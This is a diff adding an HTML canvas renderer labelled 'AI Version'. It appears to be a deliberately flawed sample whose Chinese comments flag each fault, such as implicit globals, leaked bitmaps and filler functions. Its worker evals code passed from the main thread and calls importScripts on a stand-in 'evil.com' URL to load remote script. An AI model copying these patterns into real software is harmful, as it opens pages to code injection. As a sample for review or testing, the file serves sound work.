@@ -1,0 +1,147 @@
+<!DOCTYPE html>
+<html lang="zh">
+<head>
+    <meta charset="UTF-8">
+    <!-- AI 忘了 COOP / COEP，V5 会 WARNING -->
+    <title>High Performance Renderer (AI Version)</title>
+    <style>
+        body { margin: 0; overflow: hidden; background: #000; }
+        canvas { display: block; }
+    </style>
+</head>
+<body>
+    <canvas id="mainCanvas"></canvas>
+
+    <script>
+        // ========== AI 的“高性能 Canvas 初始化” ==========
+        // ERROR: 隐式全局变量
+        canvas = document.getElementById('mainCanvas');
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+
+        // FATAL: 未检查浏览器支持，直接创建 SharedArrayBuffer
+        sharedBuffer = new SharedArrayBuffer(1024);
+        sharedView = new Int32Array(sharedBuffer);
+
+        // ========== AI 的“OffscreenCanvas 转移” ==========
+        // ERROR: 未检查 transferControlToOffscreen 支持
+        offscreen = canvas.transferControlToOffscreen();
+
+        // ========== AI 的“Web Worker 渲染线程” ==========
+        // FATAL: 动态创建 Worker 代码，使用 Blob URL
+        workerCode = `
+            let offscreenCanvas;
+            let gl;
+            let sharedView;
+
+            self.onmessage = function(e) {
+                if (e.data.type === 'init') {
+                    offscreenCanvas = e.data.canvas;
+                    sharedView = new Int32Array(e.data.sharedBuffer);
+                    
+                    // FATAL: Worker 内使用 eval 执行来自主线程的代码
+                    if (e.data.code) {
+                        eval(e.data.code);
+                    }
+
+                    // 初始化 WebGL
+                    gl = offscreenCanvas.getContext('webgl');
+                    gl.clearColor(0.0, 0.0, 0.0, 1.0);
+                    
+                    // 开始渲染循环
+                    renderLoop();
+                }
+
+                if (e.data.type === 'update') {
+                    // ERROR: 无锁更新共享内存
+                    sharedView[0] = e.data.value;
+                }
+            };
+
+            function renderLoop() {
+                // ERROR: 未处理 WebGL 上下文丢失
+                gl.clear(gl.COLOR_BUFFER_BIT);
+
+                // ERROR: 每次循环创建新的 ImageBitmap 不释放
+                const bitmap = offscreenCanvas.transferToImageBitmap();
+                
+                // 模拟渲染逻辑
+                // ...
+
+                // 请求下一帧
+                requestAnimationFrame(renderLoop);
+            }
+
+            // FATAL: importScripts 加载不可信代码
+            importScripts('https://evil.com/malicious-gl.js?' + Math.random());
+        `;
+
+        worker = new Worker(URL.createObjectURL(new Blob([workerCode], { type: 'application/javascript' })));
+
+        // ========== AI 的“主线程通信” ==========
+        // 发送初始化数据给 Worker
+        worker.postMessage({
+            type: 'init',
+            canvas: offscreen,
+            sharedBuffer: sharedBuffer,
+            code: 'console.log("Worker Injected Code")' // FATAL: 注入代码
+        }, [offscreen]);
+
+        // ========== AI 的“渲染循环” ==========
+        function mainLoop() {
+            // WARNING: setTimeout 在渲染循环中使用
+            setTimeout(() => {
+                // ERROR: 转移控制权后，主线程仍操作 Canvas（虽然 transfer 后无效，但逻辑错误）
+                // canvas.getContext('2d').fillRect(0, 0, 10, 10);
+
+                // 更新共享内存
+                Atomics.add(sharedView, 0, 1); // ERROR: 无锁竞争
+                worker.postMessage({ type: 'update', value: sharedView[0] });
+
+                // 创建 ImageBitmap 但不关闭（内存泄漏）
+                const tempCanvas = document.createElement('canvas');
+                tempCanvas.width = 100;
+                tempCanvas.height = 100;
+                const tempCtx = tempCanvas.getContext('2d');
+                tempCtx.fillRect(0, 0, 100, 100);
+                const bitmap = tempCanvas.transferToImageBitmap();
+                // bitmap.close(); // AI 忘了关闭
+
+                mainLoop();
+            }, 16); // 试图模拟 60fps
+        }
+
+        // ========== AI 的“WebGL 着色器” ==========
+        // INFO: 着色器代码未压缩
+        const vertexShaderSource = `
+            attribute vec2 a_position;
+            void main() {
+                gl_Position = vec4(a_position, 0.0, 1.0);
+            }
+        `;
+        const fragmentShaderSource = `
+            precision mediump float;
+            void main() {
+                gl_FragColor = vec4(1.0, 0.0, 0.0, 1.0);
+            }
+        `;
+
+        // ========== AI 的“冗余高性能代码” ==========
+        // 为了凑 500 行，AI 会复制大量“看起来高性能”的函数
+        function optimize_001() { return performance.now(); }
+        function optimize_002() { return performance.now(); }
+        // ... 复制 50 次 ...
+        function optimize_050() { return performance.now(); }
+
+        // 更多“性能”操作
+        const observer = new PerformanceObserver((list) => {
+            // WARNING: console.log 输出性能数据
+            console.log(list.getEntries());
+        });
+        observer.observe({ entryTypes: ['measure', 'navigation', 'resource'] });
+
+        // 初始化
+        mainLoop();
+    </script>
+</body>
+</html>
